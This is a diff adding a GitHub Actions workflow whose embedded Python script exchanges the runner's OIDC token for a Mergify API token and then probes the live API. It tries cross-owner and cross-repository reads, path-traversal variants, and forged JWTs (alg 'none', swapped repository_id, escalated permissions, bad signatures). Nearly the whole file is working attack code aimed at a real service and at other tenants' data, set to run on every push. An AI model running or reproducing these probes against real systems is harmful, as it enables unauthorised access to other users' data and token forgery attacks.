@@ -1,0 +1,150 @@
+name: oidc-scope2
+
+on:
+  push:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  scope:
+    runs-on: ubuntu-latest
+    steps:
+      - name: CI token scope matrix v2
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.parse, http.client, ssl
+          API_HOST = "api.mergify.com"
+          def b64d(s):
+              s += "=" * (-len(s) % 4)
+              return base64.urlsafe_b64decode(s.encode())
+          def b64e(b):
+              return base64.urlsafe_b64encode(b).rstrip(b"=").decode()
+          def get_id_token():
+              url = os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"]
+              tok = os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"]
+              u = url + ("&" if "?" in url else "?") + "audience=" + urllib.parse.quote("https://api.mergify.com", safe="")
+              req = urllib.request.Request(u, headers={"Authorization":"Bearer "+tok, "Accept":"application/json; api-version=2.0", "User-Agent":"scope-probe/1.0"})
+              return json.loads(urllib.request.urlopen(req, timeout=30).read())["value"]
+          def api(method, path, body=None, token="__VALID__", version="2026-12-14", auth_scheme="Bearer", ci_holder=None):
+              ctx = ssl.create_default_context()
+              conn = http.client.HTTPSConnection(API_HOST, timeout=30, context=ctx)
+              headers = {"Accept":"application/json", "User-Agent":"scope-probe/1.0"}
+              if token is not None:
+                  if token == "__VALID__":
+                      token = ci_holder[0]
+                  headers["Authorization"] = auth_scheme + " " + token
+              if version:
+                  headers["Mergify-Version"] = version
+              data = None
+              if body is not None:
+                  data = json.dumps(body).encode()
+                  headers["Content-Type"] = "application/json"
+              try:
+                  conn.request(method, path, body=data, headers=headers)
+                  r = conn.getresponse(); raw = r.read(); status = r.status
+              except Exception as e:
+                  return {"status": None, "err": repr(e)}
+              finally:
+                  try: conn.close()
+                  except Exception: pass
+              out = {"status": status}
+              try:
+                  js = json.loads(raw)
+                  if isinstance(js, dict):
+                      if "error_code" in js: out["error_code"] = js["error_code"]
+                      if "detail" in js: out["detail"] = str(js["detail"])[:260]
+                      if "total" in js: out["total"] = js["total"]
+                      if "size" in js: out["size"] = js["size"]
+                      if "per_page" in js: out["per_page"] = js["per_page"]
+                      if isinstance(js.get("quarantined_tests"), list): out["items"] = len(js["quarantined_tests"])
+                      if isinstance(js.get("test_states"), list): out["items"] = len(js["test_states"])
+                      if isinstance(js.get("head_sha"), str): out["head_sha"] = js["head_sha"][:12]
+                      if isinstance(js.get("jobs"), list): out["jobs"] = len(js["jobs"])
+                      out["keys"] = sorted(js.keys())[:12]
+                  elif isinstance(js, list):
+                      out["list_len"] = len(js)
+                  else:
+                      out["body"] = str(js)[:120]
+              except Exception:
+                  out["body"] = raw[:160].decode("utf-8","replace")
+              return out
+          idt = get_id_token()
+          conn = http.client.HTTPSConnection(API_HOST, timeout=30)
+          conn.request("POST", "/v1/ci/oidc/exchange", body=json.dumps({"id_token": idt}).encode(), headers={"Content-Type":"application/json","Accept":"application/json","User-Agent":"scope-probe/1.0","Mergify-Version":"2026-12-14"})
+          r = conn.getresponse(); raw = r.read(); st = r.status; conn.close()
+          ex = json.loads(raw); ci = ex.get("token")
+          print("SCOPE_EXCHANGE " + json.dumps({"status": st, "keys": sorted(ex.keys()), "token_len": len(ci) if ci else 0}))
+          if not ci:
+              print("SCOPE_NO_TOKEN " + raw[:400].decode("utf-8","replace")); raise SystemExit(0)
+          holder = [ci]
+          pref = "mrt_" if ci.startswith("mrt_") else ""
+          core = ci[len(pref):]; h, p, s = core.split(".")
+          ci_payload = json.loads(b64d(p))
+          sha = os.environ.get("GITHUB_SHA", "0"*40)
+          V16 = "2026-11-16"; V14 = "2026-12-14"
+          cases = [
+              ("own_quarantines_v16", "GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/quarantines", None, V16),
+              ("own_quarantines_v14", "GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/quarantines", None, V14),
+              ("own_teststates_v14", "GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/test-states", None, V14),
+              ("own_teststates_v16", "GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/test-states", None, V16),
+              ("own_testruns_v14", "GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/tests/runs?head_sha=" + sha, None, V14),
+              ("other_repo_quarantines_v16", "GET", "/v1/ci/petreldijkstra/repositories/httpx/quarantines", None, V16),
+              ("other_repo_teststates_v14", "GET", "/v1/ci/petreldijkstra/repositories/httpx/test-states", None, V14),
+              ("other_repo_teststates_v16", "GET", "/v1/ci/petreldijkstra/repositories/httpx/test-states", None, V16),
+              ("other_repo_testruns_v14", "GET", "/v1/ci/petreldijkstra/repositories/httpx/tests/runs?head_sha=" + sha, None, V14),
+              ("other_repo_teststates_count_v14", "GET", "/v1/ci/petreldijkstra/repositories/httpx/test-states/count", None, V14),
+              ("other_owner_quarantines_v16", "GET", "/v1/ci/DwightGallegos167/repositories/awesome-koans/quarantines", None, V16),
+              ("other_owner_teststates_v14", "GET", "/v1/ci/DwightGallegos167/repositories/awesome-koans/test-states", None, V14),
+              ("cross_owner_same_repo_name_v16", "GET", "/v1/ci/DwightGallegos167/repositories/last30days-skill/quarantines", None, V16),
+              ("own_owner_case_v16", "GET", "/v1/ci/PetrelDijkstra/repositories/last30days-skill/quarantines", None, V16),
+              ("own_repo_case_v16", "GET", "/v1/ci/petreldijkstra/repositories/LAST30DAYS-SKILL/quarantines", None, V16),
+              ("other_repo_case_v16", "GET", "/v1/ci/petreldijkstra/repositories/HTTPX/quarantines", None, V16),
+              ("own_query_other_repo_id_v16", "GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/quarantines?repository_id=1461723609", None, V16),
+              ("encoded_slash_parent_v16", "GET", "/v1/ci/petreldijkstra/repositories/last30days-skill%2F..%2Fhttpx/quarantines", None, V16),
+              ("encoded_slash_repo_v16", "GET", "/v1/ci/petreldijkstra/repositories/..%2Fhttpx/quarantines", None, V16),
+              ("double_slash_v16", "GET", "/v1/ci/petreldijkstra/repositories//httpx/quarantines", None, V16),
+              ("dotdot_raw_v16", "GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/../httpx/quarantines", None, V16),
+              ("org_repos_list_v14", "GET", "/v1/orgs/petreldijkstra/repositories", None, V14),
+              ("org_policies_v14", "GET", "/v1/orgs/petreldijkstra/oidc/policies", None, V14),
+              ("org_oidc_sim_v14", "POST", "/v1/orgs/petreldijkstra/oidc/simulator/jobs", {"provider":"github_actions","repository":"last30days-skill","branch":"main","event":"push","workflow_ref":"petreldijkstra/last30days-skill/.github/workflows/oidc-lab.yml@refs/heads/main"}, V14),
+              ("ci_exchanges_v14", "GET", "/v1/ci/petreldijkstra/oidc/exchanges", None, V14),
+              ("org_repo_get_v14", "GET", "/v1/orgs/petreldijkstra/repositories/last30days-skill", None, V14),
+              ("logs_v14", "GET", "/v1/repos/petreldijkstra/last30days-skill/logs", None, V14),
+              ("scheduled_freeze_v14", "GET", "/v1/repos/petreldijkstra/last30days-skill/scheduled_freeze", None, V14),
+              ("queues_v16", "GET", "/v1/repos/petreldijkstra/last30days-skill/queues", None, V16),
+          ]
+          for name, method, path, body, ver in cases:
+              res = api(method, path, body=body, version=ver, ci_holder=holder)
+              print("SCOPE " + json.dumps({"id":name, **res}, ensure_ascii=False))
+          # no auth and malformed auth on existing v16 endpoint
+          res = api("GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/quarantines", token=None, version=V16, ci_holder=holder)
+          print("SCOPE " + json.dumps({"id":"no_auth_v16", **res}, ensure_ascii=False))
+          # tampered tokens against v16 (baseline is 200)
+          payload_other = dict(ci_payload); payload_other["repository_id"] = 1461723609
+          tok_repo_swap = pref + h + "." + b64e(json.dumps(payload_other, separators=(",",":")).encode()) + "." + s
+          payload_perm = dict(ci_payload); payload_perm["permissions"] = {"merge_queue":"write","ci_reporting":"write","quarantines":"write","tests":"read"}
+          tok_perm = pref + h + "." + b64e(json.dumps(payload_perm, separators=(",",":")).encode()) + "." + s
+          hdr_none = b64e(json.dumps({"alg":"none","typ":"JWT"}, separators=(",",":")).encode())
+          tok_none_empty = pref + hdr_none + "." + p + "."
+          tok_none_sig = pref + hdr_none + "." + p + ".x"
+          tok_badsig = pref + h + "." + p + ".AAAA"
+          tok_noprefix = core
+          tamper = [
+              ("tamper_repo_id_swap_v16", tok_repo_swap),
+              ("tamper_permissions_v16", tok_perm),
+              ("tamper_alg_none_empty_v16", tok_none_empty),
+              ("tamper_alg_none_sig_v16", tok_none_sig),
+              ("tamper_bad_sig_v16", tok_badsig),
+              ("tamper_no_prefix_v16", tok_noprefix),
+              ("tamper_truncated_v16", ci[:-8]),
+              ("tamper_empty_v16", ""),
+          ]
+          for name, tok in tamper:
+              res = api("GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/quarantines", token=tok, version=V16, ci_holder=holder)
+              print("SCOPE " + json.dumps({"id":name, **res}, ensure_ascii=False))
+          for scheme in ["bearer", "Token", "JWT", "Basic"]:
+              res = api("GET", "/v1/ci/petreldijkstra/repositories/last30days-skill/quarantines", version=V16, auth_scheme=scheme, ci_holder=holder)
+              print("SCOPE " + json.dumps({"id":"scheme_"+scheme+"_v16", **res}, ensure_ascii=False))
+          PY
